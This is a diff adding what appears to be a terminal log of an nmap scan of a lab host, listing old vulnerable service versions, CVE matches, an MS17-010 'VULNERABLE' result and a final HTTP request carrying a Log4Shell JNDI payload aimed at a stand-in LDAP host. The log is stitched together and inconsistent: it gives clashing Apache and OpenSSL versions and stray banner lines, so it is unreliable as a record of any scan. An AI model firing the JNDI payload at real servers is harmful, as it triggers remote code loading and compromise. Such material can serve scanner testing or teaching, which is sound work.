@@ -1,0 +1,20 @@
+Script started on 2026-12-04
+[32mroot@kali[0m:~# nmap -sV 10.10.10.5
+Starting Nmap 7.94
+21/tcp   open  ftp         vsftpd 2.3.4
+22/tcp   open  ssh         OpenSSH 9.2p1 Debian 2+deb12u2 (protocol 2.0)
+80/tcp   open  http        Apache httpd 2.4.49 ((Unix))
+139/tcp  open  netbios-ssn Samba smbd 3.0.20-Debian (workgroup: WORKGROUP)
+8080/tcp open  http        Apache Tomcat 9.0.30
+25/tcp   open  smtp        Exim smtpd 4.94.2
+| vulners:
+|   CVE-2021-41773  7.5  https://vulners.com/cve/CVE-2021-41773
+| smb-vuln-ms17-010:
+|   VULNERABLE:
+|   State: VULNERABLE
+|   IDs:  CVE:CVE-2017-0143
+sudo version 1.9.5p2
+Server: Apache/2.4.48
+OpenSSL/1.0.1g
+OpenSSL/1.0.1e
+GET / HTTP/1.1 User-Agent: ${jndi:ldap://x/a}
